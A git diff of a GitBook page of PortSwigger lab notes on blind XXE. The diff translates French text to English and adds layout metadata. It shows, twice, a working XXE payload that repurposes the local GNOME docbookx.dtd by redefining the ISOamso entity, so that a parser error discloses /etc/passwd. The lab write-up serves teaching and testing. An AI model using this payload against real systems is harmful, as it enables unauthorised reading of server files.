@@ -1,18 +1,37 @@
 ---
+description: >-
+  XXE Reusing a Local DTD to Extract Data notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: file-code
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# XXE Reusing a Local DTD to Extract Data
 
-# XXE - Réutilisation d'une DTD locale pour extraire des données
-
-### Exploiting XXE to retrieve data by repurposing a local DTD
+### Exploiting XXE to Retrieve Data by Repurposing a Local DTD
 
 {% embed url="https://portswigger.net/web-security/xxe/blind/lab-xxe-trigger-error-message-by-repurposing-local-dtd" %}
 
-Exploitation d'une vulnérabilité XXE sur la fonctionnalité _Check stock_ : le serveur analyse du XML mais n'affiche pas directement le résultat. L'approche consiste à référencer une DTD locale présente sur le serveur et à redéfinir une entité pour provoquer une erreur contenant le contenu de `/etc/passwd`.
+Operating a XXE vulnerability on  Check stock  functionality: the server scans XML but does not show the result directly. The approach is to refer to a local DTD present on the server and redefine an entity to cause an error containing `/etc/passwd` content.
 
-Les systèmes utilisant l'environnement GNOME possèdent souvent une DTD locale située à `/usr/share/yelp/dtd/docbookx.dtd` qui définit une entité nommée `ISOamso`. On profite de cette DTD déjà présente pour injecter des entités paramétriques malicieuses
+Systems using the GNOME environment often have a local DTD located at `/usr/share/yelp/dtd/docbookx.dtd` that defines an entity named `ISOamso`. Using this already present DTD to inject malicious parametric entities
 
-Forcer le parseur XML à générer une erreur qui divulgue le contenu de `/etc/passwd` en redéfinissant une entité de la DTD locale.
+Force the XML parser to generate an error that discloses `/etc/passwd` content by redefining a local DTD entity.
 
 {% code overflow="wrap" %}
 ```xml
@@ -31,16 +50,16 @@ Forcer le parseur XML à générer une erreur qui divulgue le contenu de `/etc/p
 
 <figure><img src="../../.gitbook/assets/{B4892CC1-937D-4F7D-B0FD-B84D8D889DC7}.png" alt=""><figcaption></figcaption></figure>
 
-La tentative précédente produit une erreur côté serveur.
+The previous attempt produces a server-side error.
 
 <figure><img src="../../.gitbook/assets/{74B63CBB-7382-4266-A69F-5A4B5E1910B8}.png" alt=""><figcaption></figcaption></figure>
 
-On déclare la DTD locale et on redéfinit l'entité `ISOamso` pour injecter des entités paramétriques qui lisent `/etc/passwd` puis forcent une exfiltration par une entité inexistante afin de provoquer une erreur contenant le contenu lu.
+The local DTD is declared and the `ISOamso` entity is redefined to inject parametric entities that read `/etc/passwd` and then force an exfiltration by a non-existent entity to cause an error containing the read content.
 
 {% code overflow="wrap" fullWidth="true" %}
 ```xml
 <!DOCTYPE foo [
-<!ENTITY % local_dtd SYSTEM "file:////usr/share/yelp/dtd/docbookx.dtd"> 
+<!ENTITY % local_dtd SYSTEM "file:////usr/share/yelp/dtd/docbookx.dtd">
 <!ENTITY % ISOamso '
 <!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
 <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; exfil SYSTEM &#x27;file:///noexist/&#x25;file;&#x27;>">
@@ -48,17 +67,17 @@ On déclare la DTD locale et on redéfinit l'entité `ISOamso` pour injecter des
 &#x25;exfil;
 '>
 %local_dtd;
-]> 
+]>
 ```
 {% endcode %}
 
-Lorsque la DTD locale est incluse et que l'entité `ISOamso` est redéfinie comme ci-dessus, le parseur tente de résoudre l'entité `exfil` pointant vers un chemin non existant (`file:///noexist/...`). Cette résolution provoque une erreur du parseur qui, dans sa trace, inclut le résultat de l'expansion — c'est ainsi que le contenu de `/etc/passwd` apparaît dans le message d'erreur retourné par le serveur.
+When the local DTD is included and the `ISOamso` entity is redefined as above, the parser attempts to resolve the `exfil` entity pointing to a non-existing path (`file:///noexist/...`). This resolution causes an error of the parser which, in its trace, includes the result of expansion — that is, the content of `/etc/passwd` appears in the error message returned by the server.
 
 ```xml
 
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE foo [
-<!ENTITY % local_dtd SYSTEM "file:////usr/share/yelp/dtd/docbookx.dtd"> 
+<!ENTITY % local_dtd SYSTEM "file:////usr/share/yelp/dtd/docbookx.dtd">
 <!ENTITY % ISOamso '
 <!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
 <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; exfil SYSTEM &#x27;file:///noexist/&#x25;file;&#x27;>">
@@ -66,7 +85,7 @@ Lorsque la DTD locale est incluse et que l'entité `ISOamso` est redéfinie comm
 &#x25;exfil;
 '>
 %local_dtd;
-]> 
+]>
 <stockCheck>
 <productId>
 1
